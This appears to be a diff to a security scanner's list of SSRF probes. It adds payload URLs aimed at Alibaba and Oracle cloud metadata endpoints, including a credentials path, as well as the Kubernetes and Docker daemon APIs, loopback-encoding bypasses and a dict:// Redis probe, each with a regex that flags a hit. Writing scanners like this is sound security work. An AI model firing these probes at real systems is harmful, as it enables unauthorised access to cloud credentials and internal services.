@@ -117,7 +117,50 @@ SSRF_ACTIVE_PROBES: list[SsrfProbe] = [
         category="Cloud Metadata (DNS Rebinding Bypass)",
         expected_pattern=re.compile(r"\b(ami-id|instance-id|iam)\b", re.IGNORECASE),
     ),
-    # 10. Localhost Loopback Interface Probing
+    # 10. Alibaba Cloud ECS Metadata (100.100.100.200)
+    SsrfProbe(
+        probe_url="http://100.100.100.200/latest/meta-data/",
+        category="Cloud Metadata (Alibaba Cloud ECS)",
+        expected_pattern=re.compile(r"\b(instance-id|image-id|ram/security-credentials)\b", re.IGNORECASE),
+    ),
+    # 11. Oracle Cloud Infrastructure (OCI) Metadata
+    SsrfProbe(
+        probe_url="http://169.254.169.254/opc/v1/instance/",
+        category="Cloud Metadata (Oracle Cloud Infrastructure)",
+        expected_pattern=re.compile(r'"availabilityDomain":|"compartmentId":', re.IGNORECASE),
+        headers={"Authorization": "Bearer Oracle"},
+    ),
+    # 12. Kubernetes Cluster Internal Service DNS
+    SsrfProbe(
+        probe_url="https://kubernetes.default.svc/api/v1",
+        category="Internal Infrastructure (Kubernetes API)",
+        expected_pattern=re.compile(r'"kind":\s*"APIResourceList"|"paths":\s*\[', re.IGNORECASE),
+    ),
+    # 13. Docker Engine Daemon API
+    SsrfProbe(
+        probe_url="http://127.0.0.1:2375/version",
+        category="Internal Infrastructure (Docker Engine API)",
+        expected_pattern=re.compile(r'"ApiVersion":|"DockerVersion":', re.IGNORECASE),
+    ),
+    # 14. Octal Localhost Loopback Representation (0177.0.0.1 = 127.0.0.1)
+    SsrfProbe(
+        probe_url="http://0177.0.0.1:80/",
+        category="Internal Network (Octal Localhost Loopback)",
+        expected_pattern=None,
+    ),
+    # 15. CIDR Loopback Subnet (127.127.127.127)
+    SsrfProbe(
+        probe_url="http://127.127.127.127:80/",
+        category="Internal Network (Class A Loopback Subnet)",
+        expected_pattern=None,
+    ),
+    # 16. Protocol Smuggling & Internal Cache (Gopher / Dict)
+    SsrfProbe(
+        probe_url="dict://127.0.0.1:6379/info",
+        category="Protocol Smuggling (Dict Redis Probe)",
+        expected_pattern=re.compile(r"redis_version:|redis_mode:", re.IGNORECASE),
+    ),
+    # 17. Localhost Loopback Interface Probing
     SsrfProbe(
         probe_url="http://127.0.0.1:80/",
         category="Internal Network (Localhost Loopback)",
